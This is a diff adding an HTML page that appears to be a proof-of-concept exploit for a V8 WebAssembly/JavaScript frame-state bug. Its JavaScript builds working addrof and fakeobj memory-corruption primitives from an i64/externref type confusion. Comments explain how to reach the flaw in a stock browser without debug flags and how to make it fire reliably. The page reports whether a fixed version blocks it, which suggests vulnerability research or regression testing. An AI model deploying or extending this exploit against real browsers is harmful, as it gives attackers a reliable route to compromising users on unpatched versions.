@@ -1,0 +1,149 @@
+<!doctype html>
+<meta charset="utf-8" />
+<title>T01 — Engine Probe</title>
+<pre id="out">RUNNING</pre>
+<script>
+    "use strict";
+    // Engine probe — WebAssembly/JS frame-state interop — NO --allow-natives-syntax,
+    // NO %OptimizeFunctionOnNextCall/%DebugPrint, no command-line flags at all.
+    //
+    // The bug: JSToWasmFrameStateFunctionInfo equality omits the wasm signature, so
+    // TurboFan's GVN/CSE merges the frame states of two inlined wasm getters (one i64,
+    // one externref) differing only in signature. A lazy deopt then materialises a value
+    // with the wrong representation -> i64<->externref confusion -> addrof / fakeobj.
+    //
+    // Reaching the vulnerable codegen without test intrinsics (found by diffing forced
+    // vs natural TurboFan graphs, --trace-turbo-graph): the trigger foo(o){return o.x}
+    // is polymorphic over two maps; TurboFan inlines both getters and the PRIMARY
+    // (IfTrue) map decides which signature's frame state wins the merge and is applied
+    // to BOTH branches. We steer that from pure JS by shaping the warmup feedback (keep
+    // the wanted map primary with a 2:1 majority, end the warmup on it), then arm the
+    // lazy deopt on the other map.
+    //
+    // Reliability notes: one shared wasm instance + keeping all transient objects alive
+    // (KEEP[]) minimises GC; a few in-page retries handle firing-flakiness; an outer
+    // round-trip check rejects the occasional "dirty" confusion. ~80%+ per page load;
+    // relaunch the page on failure for ~100%.
+    const out = document.getElementById("out");
+    const log = (s) => {
+        out.textContent += "\n" + s;
+    };
+    const KEEP = []; // keep everything alive -> removes GC of our objects as a variable
+
+    const wasmBytes = new Uint8Array([
+        0, 97, 115, 109, 1, 0, 0, 0, 1, 12, 3, 96, 0, 0, 96, 0, 1, 111, 96, 0,
+        1, 126, 2, 16, 1, 3, 101, 110, 118, 8, 99, 97, 108, 108, 98, 97, 99,
+        107, 0, 0, 3, 3, 2, 1, 2, 6, 11, 2, 111, 1, 208, 111, 11, 126, 1, 66, 0,
+        11, 7, 27, 4, 5, 103, 95, 114, 101, 102, 3, 0, 5, 103, 95, 105, 54, 52,
+        3, 1, 2, 114, 114, 0, 1, 2, 114, 108, 0, 2, 10, 15, 2, 6, 0, 16, 0, 35,
+        0, 11, 6, 0, 16, 0, 35, 1, 11,
+    ]); // (env.callback) -> {g_ref:externref, g_i64:i64, rr, rl}
+    const wasmModule = new WebAssembly.Module(wasmBytes);
+
+    const W = 90000; // warmup iterations -> drives the trigger to TurboFan
+    let salt = 1;
+
+    // one shared instance reused for every attempt; callback reads outer arm-state.
+    let g_arm = false,
+        g_armProto = null;
+    const ex = new WebAssembly.Instance(wasmModule, {
+        env: {
+            callback: () => {
+                if (g_arm) g_armProto.deopt = 1;
+            },
+        },
+    }).exports;
+    KEEP.push(ex, wasmModule);
+
+    function addrof(target) {
+        for (let att = 0; att < 4; att++) {
+            function LeakI64() {}
+            function LeakRef() {} // fresh maps -> one-shot deopt
+            Object.defineProperty(LeakI64.prototype, "x", {
+                get: ex.rl,
+                configurable: true,
+            });
+            Object.defineProperty(LeakRef.prototype, "x", {
+                get: ex.rr,
+                configurable: true,
+            });
+            const foo = eval("(function leak_" + salt++ + "(o){return o.x;})");
+            const i = new LeakI64(),
+                r = new LeakRef();
+            KEEP.push(LeakI64, LeakRef, foo, i, r);
+            ex.g_ref.value = target;
+            ex.g_i64.value = 43n;
+            g_arm = false;
+            g_armProto = LeakRef.prototype;
+            for (let k = 0; k < W; k++) {
+                foo(i);
+                foo(i);
+                foo(r);
+            }
+            foo(i); // LeakI64 primary
+            g_arm = true;
+            const res = foo(r);
+            if (typeof res === "bigint" && (res & 1n) === 1n) return res; // tagged pointer
+        }
+        return null;
+    }
+
+    function fakeobj(taggedAddr) {
+        for (let att = 0; att < 4; att++) {
+            function MRef() {}
+            function MI64() {}
+            Object.defineProperty(MRef.prototype, "x", {
+                get: ex.rr,
+                configurable: true,
+            });
+            Object.defineProperty(MI64.prototype, "x", {
+                get: ex.rl,
+                configurable: true,
+            });
+            const foo = eval("(function fake_" + salt++ + "(o){return o.x;})");
+            const r = new MRef(),
+                i = new MI64();
+            KEEP.push(MRef, MI64, foo, i, r);
+            ex.g_ref.value = { placeholder: 1 };
+            ex.g_i64.value = taggedAddr;
+            g_arm = false;
+            g_armProto = MI64.prototype;
+            for (let k = 0; k < W; k++) {
+                foo(r);
+                foo(r);
+                foo(i);
+            }
+            foo(r); // MRef primary
+            g_arm = true;
+            const res = foo(i);
+            if (typeof res === "object" && res !== null) return res;
+        }
+        return null;
+    }
+
+    try {
+        let ok = false;
+        for (let round = 0; round < 3 && !ok; round++) {
+            // outer retry rejects dirty confusions
+            const o = { magic: 0x1337 };
+            KEEP.push(o);
+            const a = addrof(o);
+            if (a === null) continue;
+            const back = fakeobj(a);
+            if (back === o) {
+                log("ref(o)             = 0x" + a.toString(16));
+                log("roundtrip ok : true");
+                log(
+                    "T01-REF-MISMATCH-CONFIRMED  (stock engine, no flags, no debug intrinsics)",
+                );
+                ok = true;
+            }
+        }
+        if (!ok)
+            log(
+                "T01-REF-MISMATCH-NOT-REACHED: behaviour matches the fixed engine (expected on 147.0.7727.101+)",
+            );
+    } catch (e) {
+        log("T01-REF-MISMATCH-NOT-REACHED: " + e.message);
+    }
+</script>
